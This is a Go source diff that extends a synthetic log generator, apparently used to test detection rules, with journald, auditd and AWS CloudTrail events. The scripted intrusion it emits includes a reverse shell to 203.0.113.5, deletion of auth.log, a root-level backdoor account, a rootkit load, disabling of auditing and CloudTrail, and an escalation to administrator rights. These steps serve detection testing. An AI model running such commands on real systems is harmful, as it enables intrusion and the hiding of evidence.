@@ -6,6 +6,8 @@ import (
 	"encoding/json"
 	"fmt"
 	"math/rand/v2"
+	"strconv"
+	"strings"
 	"time"
 )
 
@@ -38,6 +40,36 @@ func process(at time.Time, user, parent, image, cmd string) Line {
 		map[string]any{"EventID": 1, "user": user, "ParentImage": parent, "Image": image, "CommandLine": cmd, "message": cmd})
 }
 
+// journal writes an entry as journald stores it. exe is the program that really wrote it.
+func journal(at time.Time, host, app, exe, msg string) Line {
+	b, _ := json.Marshal(map[string]string{"__REALTIME_TIMESTAMP": strconv.FormatInt(at.UnixMicro(), 10), "_HOSTNAME": host,
+		"SYSLOG_IDENTIFIER": app, "_EXE": exe, "_UID": "34", "_PID": "5120", "PRIORITY": "6", "MESSAGE": msg})
+	return Line{"journald", string(b), at}
+}
+
+func execve(at time.Time, host string, args ...string) Line {
+	var b strings.Builder
+	fmt.Fprintf(&b, "node=%s type=EXECVE msg=audit(%d.%03d:%d): argc=%d", host, at.Unix(), at.Nanosecond()/1e6, 1000+at.Unix()%9000, len(args))
+	for i, a := range args {
+		fmt.Fprintf(&b, " a%d=%q", i, a)
+	}
+	return Line{"auditd", b.String(), at}
+}
+
+func aws(at time.Time, service, name, kind, user, ip string, more map[string]any) Line {
+	m := map[string]any{"eventVersion": "1.11", "eventTime": at.UTC().Format(time.RFC3339Nano), "eventSource": service + ".amazonaws.com", "eventName": name,
+		"awsRegion": "eu-central-1", "sourceIPAddress": ip, "recipientAccountId": "111122223333", "userIdentity": map[string]any{"type": kind, "userName": user}}
+	for k, v := range more {
+		m[k] = v
+	}
+	b, _ := json.Marshal(m)
+	return Line{"cloudtrail", string(b), at}
+}
+
+func consoleLogin(at time.Time, kind, user, ip, result, mfa string) Line {
+	return aws(at, "signin", "ConsoleLogin", kind, user, ip, map[string]any{"responseElements": map[string]any{"ConsoleLogin": result}, "additionalEventData": map[string]any{"MFAUsed": mfa}})
+}
+
 const (
 	browser = "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.0 Safari/605.1.15"
 	explore = `C:\Windows\explorer.exe`
@@ -67,6 +99,14 @@ func Benign(r *rand.Rand, at time.Time) Line {
 		return syslog(at, host, fmt.Sprintf("sshd[%d]", 1000+r.IntN(60000)), fmt.Sprintf("Failed password for %s from %s port %d ssh2", user, inside, 1024+r.IntN(60000)))
 	case n < 86:
 		return syslog(at, host, "sudo", fmt.Sprintf(" %s : TTY=pts/0 ; PWD=/home/%s ; USER=root ; COMMAND=%s", user, user, pick(r, []string{"/usr/bin/systemctl restart nginx", "/usr/bin/apt update", "/usr/bin/tail /var/log/syslog", "/usr/bin/find /srv -name core"})))
+	case n < 88:
+		return execve(at, host, pick(r, [][]string{{"/usr/bin/ls", "-la", "/tmp/"}, {"modprobe", "overlay"}, {"/sbin/auditctl", "-l"}, {"/usr/bin/python3", "/srv/report.py"}})...)
+	case n < 89:
+		return consoleLogin(at, "IAMUser", user, inside, "Success", "Yes")
+	case n < 90:
+		return aws(at, "iam", "AttachRolePolicy", "IAMUser", user, inside, map[string]any{"requestParameters": map[string]any{"policyArn": "arn:aws:iam::aws:policy/ReadOnlyAccess"}})
+	case n < 91:
+		return journal(at, host, "sudo", "/usr/bin/sudo", fmt.Sprintf("%s : TTY=pts/0 ; PWD=/home/%s ; USER=root ; COMMAND=/usr/bin/apt update", user, user))
 	case n < 92:
 		return syslog(at, host, "CRON[311]", "(root) CMD (/usr/lib/sysstat/sa1 1 1)")
 	default:
@@ -76,7 +116,7 @@ func Benign(r *rand.Rand, at time.Time) Line {
 }
 
 // AttackLength is the time between the first and last step of Attack.
-const AttackLength = 4*time.Minute + 22*time.Second
+const AttackLength = 5*time.Minute + 12*time.Second
 
 // Attack returns a multi-stage intrusion whose last step happens at end.
 // Together with the other scenarios it triggers every bundled rule.
@@ -115,7 +155,21 @@ func Attack(r *rand.Rand, end time.Time) []Line {
 		syslog(step(10*time.Second), "web-1", "useradd[4190]", "new user: name=sysd, UID=0, GID=0, home=/root, shell=/bin/bash, from=/dev/pts/3"),
 		syslog(step(10*time.Second), "web-1", "sudo", "  backup : TTY=pts/3 ; PWD=/ ; USER=root ; COMMAND=/bin/bash -c bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
 		syslog(step(10*time.Second), "web-1", "sudo", "  backup : TTY=pts/3 ; PWD=/ ; USER=root ; COMMAND=/bin/rm -f /var/log/auth.log"),
+		execve(step(5*time.Second), "web-1", "/tmp/.x/linpeas", "-a"),
+		execve(step(5*time.Second), "web-1", "/sbin/insmod", "/root/.x/rk.ko"),
+		execve(step(5*time.Second), "web-1", "auditctl", "-e", "0"),
+		journal(step(5*time.Second), "web-1", "sshd", "/usr/bin/logger", "Accepted publickey for ayse from 10.20.1.7 port 50122 ssh2"),
 		syslog(step(10*time.Second), "db-1", "sshd[991]", fmt.Sprintf("Accepted password for root from %s port 40200 ssh2", brute)),
+	)
+	// Cloud keys found on the server lead to the AWS account.
+	for range 6 {
+		add(consoleLogin(step(2*time.Second), "IAMUser", "deploy", brute, "Failure", "No"))
+	}
+	add(
+		consoleLogin(step(3*time.Second), "IAMUser", "deploy", brute, "Success", "No"),
+		aws(step(5*time.Second), "iam", "AttachUserPolicy", "IAMUser", "deploy", brute, map[string]any{"requestParameters": map[string]any{"userName": "deploy", "policyArn": "arn:aws:iam::aws:policy/AdministratorAccess"}}),
+		aws(step(5*time.Second), "cloudtrail", "StopLogging", "IAMUser", "deploy", brute, map[string]any{"requestParameters": map[string]any{"name": "main"}}),
+		consoleLogin(step(5*time.Second), "Root", "", brute, "Success", "No"),
 	)
 	// Second foothold through a malicious document.
 	word := `C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE`
